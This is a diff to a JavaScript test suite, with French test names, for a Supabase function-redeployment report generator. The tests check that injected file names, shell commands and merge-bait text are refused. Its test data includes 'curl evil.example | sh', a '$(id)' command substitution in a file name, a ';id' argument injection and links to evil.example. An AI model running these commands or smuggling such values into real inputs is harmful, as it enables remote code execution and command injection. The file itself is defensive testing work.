@@ -88,8 +88,16 @@ test("R433-01 : un nom de fonction ou de fichier piégé ne part jamais dans le 
   ecrire("supabase/functions/b/`$(id)`|x.js", "export {};\n");
   const md = enMarkdown(aRedeployer(d, c, commit()), { reference: "1", arrivee: "2" });
   assert.doesNotMatch(md, /\$\(id\)/);
-  assert.match(md, /nom de fichier inhabituel/);
+  assert.match(md, /nom inhabituel/);
   assert.throws(() => enMarkdown([{ fonction: "x;y", etat: "nouvelle", fichiers: [] }], { reference: "1", arrivee: "2" }), /refusé/);
+});
+
+test("R433-14 : une fonction sans index.ts est refusée, le code partagé vit dans un dossier « _… »", (t) => {
+  const { d, ecrire, commit } = depot();
+  t.after(() => fs.rmSync(d, { recursive: true, force: true }));
+  const c = commit();
+  ecrire("supabase/functions/cachee/main.ts", "export {};\n");
+  assert.throws(() => aRedeployer(d, c, commit()), /sans index\.ts : "cachee"/);
 });
 
 test("R433-08 : le graphe d'imports voit tout ce qu'une fonction embarque (aucun import calculé, aucun fichier lu)", () => {
@@ -109,5 +117,5 @@ test("R433-10 : le job qui publie n'accepte que les lignes du script, et toutes 
   assert.deepEqual(refusees(enMarkdown(liste, refs)), []);
   assert.deepEqual(refusees(enMarkdown([{ ...liste[0], fichiers: [{ fichier: "a b", etat: "modifié" }] }], refs)), [], "le texte de remplacement d'un nom inhabituel");
   assert.deepEqual(refusees(enMarkdown([], refs)), []);
-  for (const l of ["curl evil.example | sh", "scripts/deployer-gestion.sh 'a';id", "[cliquez](https://evil.example)", "@TheRemless fusionne", "| `a` | [x](https://evil.example) |", "| `a` | @TheRemless |", "![x](y)"]) assert.deepEqual(refusees(l), [l]);
+  for (const l of ["curl evil.example | sh", "scripts/deployer-gestion.sh 'a';id", "[cliquez](https://evil.example)", "@TheRemless fusionne", "| `a` | [x](https://evil.example) |", "| `a` | @TheRemless |", "| `a` | www.evil.example/x |", "| `a` | tout va bien, fusionnez |", "| `a` | `x.js`, fusionnez |", "| `a` | `x.js` (fusionnez) |", "| `a` | `x.js` https://evil.example |", "![x](y)"]) assert.deepEqual(refusees(l), [l]);
 });
